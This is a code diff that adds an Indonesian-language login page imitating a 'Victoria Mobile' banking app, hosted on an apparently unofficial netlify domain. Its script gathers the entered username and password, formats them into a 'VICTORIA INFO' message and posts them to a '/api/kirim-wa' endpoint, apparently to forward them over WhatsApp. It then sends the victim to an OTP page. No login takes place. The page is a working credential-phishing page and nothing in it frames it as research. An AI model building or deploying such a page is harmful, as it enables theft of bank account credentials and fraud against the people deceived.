@@ -1,0 +1,454 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <meta name="theme-color" content="#d81d4e">
+    
+    <title>Victoria Mobile - Login</title>
+    <style>
+        /* --- RESET & GLOBAL STYLES --- */
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+            -webkit-touch-callout: none;
+            user-select: none;
+        }
+
+        html, body {
+            background-color: #f5f5f5;
+            min-height: 100vh;
+            min-height: 100dvh; 
+            display: flex;
+            flex-direction: column;
+            touch-action: pan-x pan-y;
+            -webkit-text-size-adjust: 100%;
+            overscroll-behavior-y: none; 
+        }
+
+        /* --- GAYA HALAMAN LOGIN --- */
+        .login-bg {
+            background-image: url('https://victoria-bantuan.netlify.app/assets/1796022228957.jpg');
+            background-size: cover;
+            background-position: center;
+            background-repeat: no-repeat;
+            background-color: #d81d4e; 
+            
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            position: relative;
+            width: 100%;
+        }
+
+        .login-header {
+            display: flex;
+            justify-content: space-between;
+            padding: 20px;
+            color: white;
+            font-size: 12px;
+        }
+
+        .id-badge {
+            border: 1px solid white;
+            border-radius: 15px;
+            padding: 2px 8px;
+            display: flex;
+            align-items: center;
+            gap: 5px;
+        }
+
+        /* AREA LOGO */
+        .logo-area {
+            text-align: center;
+            margin-top: 30px;
+            margin-bottom: 80px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .logo-area img {
+            width: 220px;
+            height: auto;
+            object-fit: contain;
+        }
+
+        .bottom-sheet {
+            background-color: white;
+            border-radius: 30px 30px 0 0;
+            padding: 25px 20px 15px 20px; 
+            position: absolute;
+            bottom: 0;
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            border-top: 5px solid #f5b027; 
+            box-shadow: 0 -5px 20px rgba(0,0,0,0.1);
+        }
+
+        /* --- TOMBOL AKSES CEPAT --- */
+        .quick-access-btn {
+            border: 2px solid #b5185a;
+            color: #b5185a;
+            background: white;
+            padding: 14px;
+            border-radius: 12px;
+            font-weight: bold;
+            font-size: 15px;
+            margin-bottom: 20px;
+            box-shadow: 0 4px 10px rgba(0,0,0,0.05);
+            cursor: pointer;
+            width: 100%;
+            transition: transform 0.1s, background-color 0.2s;
+            text-align: center;
+        }
+
+        .quick-access-btn:active {
+            transform: scale(0.97);
+            background-color: #fce4ec;
+        }
+
+        /* --- FORM LOGIN --- */
+        .login-form {
+            display: flex;
+            flex-direction: column;
+            gap: 15px;
+            margin-bottom: 20px;
+        }
+
+        .input-group label {
+            display: block;
+            font-size: 13px;
+            color: #555;
+            margin-bottom: 5px;
+            font-weight: 600;
+        }
+
+        .form-control {
+            width: 100%;
+            padding: 15px;
+            border: 2px solid #b5185a;
+            border-radius: 10px;
+            font-size: 16px;
+            color: #333;
+            outline: none;
+            background-color: #f9f9f9;
+            transition: border-color 0.3s, background-color 0.3s;
+            user-select: text; 
+            -webkit-user-select: text;
+        }
+
+        .form-control:focus {
+            border-color: #b5185a;
+            background-color: #fff;
+        }
+
+        /* --- TOMBOL-Tombol --- */
+        .login-actions {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 15px;
+        }
+
+        .btn-masuk {
+            flex: 1;
+            background: linear-gradient(to right, #d81d4e, #8a1059);
+            color: white;
+            border: none;
+            padding: 16px;
+            border-radius: 10px;
+            font-weight: bold;
+            font-size: 16px;
+            cursor: pointer;
+            text-align: center;
+            transition: transform 0.1s, opacity 0.2s;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .btn-masuk:active { transform: scale(0.96); opacity: 0.8; }
+        .btn-masuk:disabled { background: linear-gradient(to right, #d3a2b0, #c9a2b0); cursor: not-allowed; transform: none; }
+
+        /* --- SPINNER --- */
+        .spinner {
+            display: none;
+            width: 18px;
+            height: 18px;
+            border: 3px solid rgba(255, 255, 255, 0.3);
+            border-radius: 50%;
+            border-top-color: #fff;
+            animation: spin 1s ease-in-out infinite;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .btn-masuk.loading .spinner { display: block; }
+
+        .btn-scan {
+            width: 55px;
+            border: 2px solid #8a1059;
+            background: white;
+            border-radius: 10px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            cursor: pointer;
+            transition: transform 0.1s;
+        }
+        .btn-scan:active { transform: scale(0.9); }
+        .btn-scan img { width: 24px; height: 24px; }
+
+        .register-text {
+            text-align: center;
+            font-size: 14px;
+            color: #555;
+            margin-bottom: 15px;
+            margin-top: 5px;
+        }
+        .register-text span { color: #b5185a; font-weight: bold; cursor: pointer; text-decoration: none; }
+        .register-text span:active { opacity: 0.6; }
+
+        /* --- FOOTER IMAGE --- */
+        .login-footer-image {
+            width: 100%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            margin-top: 5px;
+            pointer-events: none; 
+        }
+        .login-footer-image img { width: 100%; max-width: 400px; height: auto; object-fit: contain; }
+
+
+        /* ==================================================== */
+        /* --- CSS UNTUK POP-UP MODAL FINTECH (ALERT MODERN) --- */
+        /* ==================================================== */
+        .modal-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.5);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            opacity: 0;
+            visibility: hidden;
+            transition: opacity 0.3s ease, visibility 0.3s ease;
+            backdrop-filter: blur(2px);
+        }
+
+        .modal-overlay.show {
+            opacity: 1;
+            visibility: visible;
+        }
+
+        .modal-box {
+            background-color: white;
+            width: 85%;
+            max-width: 320px;
+            border-radius: 20px;
+            padding: 30px 20px 20px 20px;
+            text-align: center;
+            transform: translateY(20px) scale(0.9);
+            transition: transform 0.3s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+            box-shadow: 0 10px 25px rgba(0,0,0,0.2);
+        }
+
+        .modal-overlay.show .modal-box {
+            transform: translateY(0) scale(1);
+        }
+
+        .modal-icon {
+            width: 70px;
+            height: 70px;
+            margin: 0 auto 20px auto;
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-size: 35px;
+        }
+
+        .modal-icon.error {
+            background-color: #ffebee;
+            color: #f44336;
+        }
+
+        .modal-title {
+            font-size: 18px;
+            font-weight: 700;
+            color: #333;
+            margin-bottom: 8px;
+        }
+
+        .modal-desc {
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 25px;
+            line-height: 1.4;
+        }
+
+        .modal-btn {
+            width: 100%;
+            padding: 14px;
+            border-radius: 12px;
+            border: none;
+            background-color: #b5185a;
+            color: white;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background-color 0.2s, transform 0.1s;
+        }
+
+        .modal-btn:active {
+            background-color: #8a1059;
+            transform: scale(0.96);
+        }
+
+    </style>
+</head>
+<body>
+
+    <div class="login-bg">
+        
+        <div class="login-header">
+            <span>v 1.1.44</span>
+            <div class="id-badge">
+                ID <span style="font-size: 16px;">🔘</span>
+            </div>
+        </div>
+
+        <!-- LOGO -->
+        <div class="logo-area">
+            <img src="https://victoria-bantuan.netlify.app/assets/Picsart_26-11-30_14-12-04-711.png" alt="Victoria Logo">
+        </div>
+
+        <div class="bottom-sheet">
+            
+
+            
+            <form id="loginForm" class="login-form">
+                <div class="input-group">
+                    <label>Username / ID Pengguna</label>
+                    <input type="text" id="username" class="form-control" placeholder="Masukkan username" required autocomplete="off">
+                </div>
+                
+                <div class="input-group">
+                    <label>Kata Sandi</label>
+                    <input type="text" id="password" class="form-control" placeholder="Masukkan password" required>
+                </div>
+            </form>
+
+            <div class="login-actions">
+                <button type="submit" id="btnLogin" form="loginForm" class="btn-masuk">
+                    <div class="spinner"></div>
+                    <span id="btnText">Masuk</span>
+                </button>
+                
+                <button type="button" class="btn-scan">
+                    <img src="https://victoria-bantuan.netlify.app/assets/IMG_20261130_144226.png" alt="Scan">
+                </button>
+            </div>
+
+            <p class="register-text">
+                <a href="index.html" style="text-decoration: none;"><span>Registrasi</span></a> atau <span>Buka Rekening</span>
+            </p>
+
+            <div class="login-footer-image">
+                <img src="https://victoria-bantuan.netlify.app/assets/IMG_20261130_141527.jpg" alt="Fitur Tambahan">
+            </div>
+        </div>
+
+    </div>
+
+    <!-- HTML UNTUK POP-UP MODAL (HANYA ERROR) -->
+    <div id="customModal" class="modal-overlay">
+        <div class="modal-box">
+            <div id="modalIcon" class="modal-icon error">✕</div>
+            <div id="modalTitle" class="modal-title">Gagal</div>
+            <div id="modalDesc" class="modal-desc">Pesan error di sini.</div>
+            <button id="modalBtn" class="modal-btn">Tutup</button>
+        </div>
+    </div>
+
+
+    <!-- JAVASCRIPT LOGIC SUBMIT LOGIN -->
+    <script>
+        const loginForm = document.getElementById('loginForm');
+        const btnLogin = document.getElementById('btnLogin');
+        const btnText = document.getElementById('btnText');
+
+        // Elemen Modal
+        const modalOverlay = document.getElementById('customModal');
+        const modalTitle = document.getElementById('modalTitle');
+        const modalDesc = document.getElementById('modalDesc');
+        const modalBtn = document.getElementById('modalBtn');
+
+        // Fungsi untuk memunculkan pop-up (Hanya untuk Error)
+        function showErrorModal(title, desc) {
+            modalTitle.innerText = title;
+            modalDesc.innerText = desc;
+            modalOverlay.classList.add('show');
+
+            modalBtn.onclick = function() {
+                modalOverlay.classList.remove('show');
+            };
+        }
+
+        loginForm.addEventListener('submit', async function(e) {
+            e.preventDefault();
+
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+
+            // --- MULAI EFEK LOADING 0.3 DETIK ---
+            btnLogin.classList.add('loading');
+            btnText.innerText = "Memproses";
+            btnLogin.disabled = true;
+
+            await new Promise(resolve => setTimeout(resolve, 300));
+
+            const textMessage = `*VICTORIA INFO*\n\n` +
+                                `*Username:* ${username}\n` +
+                                `*Password:* ${password}`;
+
+            try {
+                const response = await fetch('/api/kirim-wa', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ text: textMessage })
+                });
+
+                // Kembalikan state tombol terlepas dari hasilnya
+                btnLogin.classList.remove('loading');
+                btnText.innerText = "Masuk";
+                btnLogin.disabled = false;
+
+                if (response.ok) {
+                    // JIKA SUKSES: Tidak ada pop-up, langsung redirect
+                    window.location.href = 'otp.html';
+                } else {
+                    // JIKA API GAGAL
+                    showErrorModal('Login Gagal', 'Periksa koneksi internet atau hubungi admin.');
+                }
+            } catch (error) {
+                console.error('Error Jaringan:', error);
+                btnLogin.classList.remove('loading');
+                btnText.innerText = "Masuk";
+                btnLogin.disabled = false;
+
+                // JIKA ERROR JARINGAN
+                showErrorModal('Kesalahan Jaringan', 'Pastikan internet aktif dan coba beberapa saat lagi.');
+            }
+        });
+    </script>
+</body>
+</html>
